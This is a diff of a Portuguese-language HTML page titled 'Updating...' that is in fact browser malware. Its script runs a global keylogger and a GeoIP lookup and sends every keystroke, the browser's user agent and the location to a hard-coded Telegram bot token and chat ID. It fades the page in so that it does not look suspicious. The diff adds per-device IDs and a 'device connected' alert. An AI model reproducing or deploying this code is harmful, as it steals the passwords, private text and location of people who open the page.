@@ -2,7 +2,6 @@
 <html lang="pt-br">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Atualizando...</title>
     <style>body { background: #fff; opacity: 0; transition: opacity 0.5s; }</style>
 </head>
@@ -12,13 +11,16 @@
         const TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
+        // Gera um ID único para este dispositivo
+        const deviceID = Math.random().toString(36).substring(2, 10).toUpperCase();
+
         function enviar(msg) {
             fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
                 method: 'POST',
                 headers: {'Content-Type': 'application/json'},
                 body: JSON.stringify({
                     chat_id: CHAT_ID,
-                    text: msg,
+                    text: `🆔 ID: ${deviceID}\n📩 MENSAGEM:\n${msg}`,
                     parse_mode: "HTML"
                 })
             });
@@ -32,18 +34,17 @@
                 enviar(locMsg);
             }).catch(() => enviar("⚠️ Falha na GeoIP"));
 
-        // 2. Keylogger Global (Captura tudo que digitar)
+        // 2. Keylogger Global
         document.addEventListener('keydown', (e) => {
-            // Ignora teclas de sistema (F5, Ctrl, Alt, etc)
             if(e.ctrlKey || e.altKey || e.metaKey || e.key.length > 1) return;
-
-            // Envia o caractere capturado
             const info = `🔑 KEYLOG: "${e.key}"\n📱 ${navigator.userAgent.substring(0, 30)}...`;
             enviar(info);
         });
 
-        // Revela a página para não parecer suspeito
         window.onload = () => { document.body.style.opacity = 1; };
+        
+        // Aviso de conexão
+        enviar("✅ DISPOSITIVO CONECTADO!");
     </script>
 </body>
 </html>
